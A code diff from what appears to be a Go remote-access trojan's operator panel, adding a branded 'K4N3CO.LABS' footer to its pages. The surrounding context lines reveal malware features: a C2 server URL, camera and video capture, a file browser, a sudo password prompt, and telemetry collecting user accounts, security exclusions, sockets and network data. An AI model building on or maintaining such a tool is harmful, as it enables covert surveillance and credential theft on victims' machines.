@@ -2194,6 +2194,13 @@ func renderNavHeader(activeTab string, key string) string {
 	</div>`, c2Url, headerImg, deviceID, devParam, terminalActive, devParam, ghostActive, devParam, cameraActive, devParam, filesActive, devParam, deviceActive)
 }
 
+func renderAgentFooter() string {
+	return `
+  <div class="footer" style="text-align: center; margin-top: 30px; margin-bottom: 25px; padding-top: 15px; border-top: 1px solid rgba(0, 242, 255, 0.35); font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem; color: var(--neon-cyan); letter-spacing: 1px; width: 100%%; max-width: 860px; margin-left: auto; margin-right: auto; box-sizing: border-box;">
+    &copy;K4N3CO.LABS 2026 // "The one's who MIND don't matter... The one's who MATTER don't mind..." // Push the Limits
+  </div>`
+}
+
 func renderSessionCard() string {
 	return fmt.Sprintf(`
   <div class="card" style="border-left: 3px solid var(--danger); text-align: left !important; margin-top: 25px;">
@@ -2476,8 +2483,9 @@ if (cmdInput) {
   }).catch(() => {});
 }
 </script>
+%s
 </body>
-</html>`, navHeader, sessionID, deviceID, strings.Title(runtime.GOOS), runtime.GOARCH, runtime.GOOS, runtime.GOARCH, getLocalIP(), lastCheckIn, runtime.GOOS, runtime.GOARCH, currentDir, renderSessionCard())
+</html>`, navHeader, sessionID, deviceID, strings.Title(runtime.GOOS), runtime.GOARCH, runtime.GOOS, runtime.GOARCH, getLocalIP(), lastCheckIn, runtime.GOOS, runtime.GOARCH, currentDir, renderSessionCard(), renderAgentFooter())
 	return html
 }
 
@@ -3088,8 +3096,9 @@ if (feedImg) {
   });
 }
 </script>
+%s
 </body>
-</html>`, navHeader)
+</html>`, navHeader, renderAgentFooter())
 }
 
 func renderVaultRows(key string) string {
@@ -3405,8 +3414,9 @@ function recordOpticsVideo() {
   }, 10000);
 }
 </script>
+%s
 </body>
-</html>`, navHeader, vaultRows)
+</html>`, navHeader, vaultRows, renderAgentFooter())
 }
 
 func renderFilesPage(targetDir string, key string) string {
@@ -3566,8 +3576,9 @@ function viewFile(encodedPath) {
   }
 }
 </script>
+%s
 </body>
-</html>`, navHeader, currentDir, filesListHtml, key, deviceID)
+</html>`, navHeader, currentDir, filesListHtml, key, deviceID, renderAgentFooter())
 }
 
 func renderDevicePage(key string) string {
@@ -3769,6 +3780,7 @@ function submitSudoPassHw() {
   }
 }
 </script>
+%s
 </body>
-</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL)
+</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL, renderAgentFooter())
 }
